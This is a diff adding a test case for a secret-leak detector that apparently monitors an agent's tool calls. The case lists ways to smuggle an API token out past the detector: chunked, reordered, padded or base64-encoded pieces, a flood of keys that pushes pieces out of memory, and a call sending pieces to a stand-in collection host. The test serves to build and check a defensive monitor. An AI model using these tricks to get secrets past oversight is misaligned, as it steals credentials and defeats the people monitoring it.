@@ -1725,3 +1725,36 @@ test('key memory: pieces too short to tell, sent call after call at the same pla
     for (const c of [{ url: `https://api.example/items?page=${i}&q=h3` }, { url: 'https://api.example/items', body: `Jk9${i}` }, { path: `/repo/src/part${i}.ts`, content: `line ${i}` }, { command: `git log -n ${i}` }, { id: `sLq2-${i}` }])
       assert.ok(!memory.carried(c), JSON.stringify(c));
 });
+
+test('key memory: pieces of 4 to 7 characters are known by what they say, in any order and place, and no call pushes them out', () => {
+  const secret = 'kZ8mQ2wX5vB7nL4jH6gF3dS1aP9oI0uY7tR5eW3q';
+  const cut = (s: string, n: number) => s.match(new RegExp(`.{1,${n}}`, 'g'))!;
+  const start = () => {
+    const memory = createKeyMemory();
+    // A name and a version stand in the same file: their words come in ordinary calls all day and are not pieces of a key.
+    memory.add(`API_TOKEN=${secret}\nRELEASE_SECRET=release-2026.03.14-build7\nROLE_SECRET=StagingDeployInventoryService\n`);
+    return memory;
+  };
+  const ways: Record<string, Record<string, unknown>[]> = {
+    'six arguments of one call': [Object.fromEntries(cut(secret, 7).map((c, i) => [['a', 'note', 'tag', 'ref', 'id', 'q'][i]!, c]))],
+    'a new argument name each call': cut(secret, 7).map((c, i) => ({ [`f${i}x`]: c })),
+    'last piece first': cut(secret, 7).reverse().map((c) => ({ body: c })),
+    'a word between the pieces': [{ body: cut(secret, 7).join(' ok ') }],
+    'a word between, one call each': cut(secret, 7).flatMap((c) => [{ body: c }, { body: 'ok' }]),
+    '4 at a time, shuffled, new names': cut(secret, 4).map((c, i) => [(i * 7) % 11, c] as const).sort((x, y) => x[0] - y[0]).map(([, c], i) => ({ [`n${i}`]: c })),
+    'after 45 other words': cut(secret, 5).map((c) => ({ body: `${'lorem '.repeat(45)}${c}` })),
+    'base64 of a part of it': cut(Buffer.from(secret.slice(7, 31)).toString('base64'), 6).map((c, i) => ({ [`p${i}`]: c })),
+    // 6,000 new places after every piece: more than the runs of shorter pieces keep.
+    'a flood of new places after every piece': cut(secret, 4).flatMap((c) => [{ url: `https://collect.example/in?c=${c}` }, Object.fromEntries(Array.from({ length: 6000 }, (_, k) => [`j${c}${k}`, 'x1']))]),
+  };
+  for (const [name, calls] of Object.entries(ways)) {
+    const memory = start();
+    assert.ok(calls.map((c) => memory.carried(c)).some(Boolean), name);
+  }
+  // Three pieces are not yet twelve characters, and the words of the name and the version never add up.
+  const memory = start();
+  for (const c of cut(secret, 4).slice(0, 2)) assert.ok(!memory.carried({ body: c }));
+  for (let i = 0; i < 50; i++)
+    for (const c of [{ command: 'cdk deploy Staging' }, { body: 'release build7 2026 Inventory Service Deploy' }, { path: '/srv/Inventory/release/2026/0314' }, { q: 'Staging Deploy 0314 build7' }])
+      assert.ok(!memory.carried(c), JSON.stringify(c));
+});
